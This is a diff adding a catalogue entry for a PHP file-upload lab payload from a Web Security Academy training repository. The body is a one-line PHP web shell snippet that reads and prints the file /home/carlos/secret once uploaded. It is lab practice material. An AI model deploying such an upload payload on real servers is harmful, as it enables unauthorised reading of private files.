@@ -1,0 +1,24 @@
+id: wsa/file-upload-vulnerabilities/lab-07/test.php
+title: test.php
+category: Payloads
+tool: null
+vuln_class: File Upload Vulnerabilities
+tags:
+- wsa
+- file-upload-vulnerabilities
+- php
+source_repo: Web-Security-Academy-Series
+source_path: file-upload-vulnerabilities/lab-07/test.php
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/file-upload-vulnerabilities/lab-07/test.php
+source_license: GPL-3.0-or-later
+upstream_hash: dd842cac3c2a80080c66ef41d00e8a3597ba11e0770fa0c2a78b6f833c949568
+ingest_hash: c266f70d70da79d4e21f5dface9605fbc3641819c7fcaaabca432280874f5ddc
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  # test.php
+
+  ```php
+  <?php echo file_get_contents('/home/carlos/secret'); ?>
+  ```
